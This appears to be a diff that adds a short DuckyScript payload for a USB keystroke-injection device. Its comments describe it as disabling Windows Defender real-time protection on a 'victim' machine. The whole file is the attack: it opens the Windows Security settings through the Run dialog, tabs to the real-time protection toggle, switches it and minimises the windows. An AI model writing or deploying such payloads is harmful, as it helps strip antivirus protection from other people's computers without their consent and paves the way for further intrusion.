@@ -1,0 +1,19 @@
+REM Made by GoofyKetchup - Disable real time protection
+REM Often require the victim to be logged as an admin
+REM If real time protection is already disabled, it will enable it.
+DELAY 500
+GUI R
+DELAY 400
+STRING windowsdefender:
+ENTER
+DELAY 1000
+ENTER
+DELAY 200
+TAB
+TAB
+TAB
+TAB
+ENTER
+DELAY 200
+SPACE
+GUI D
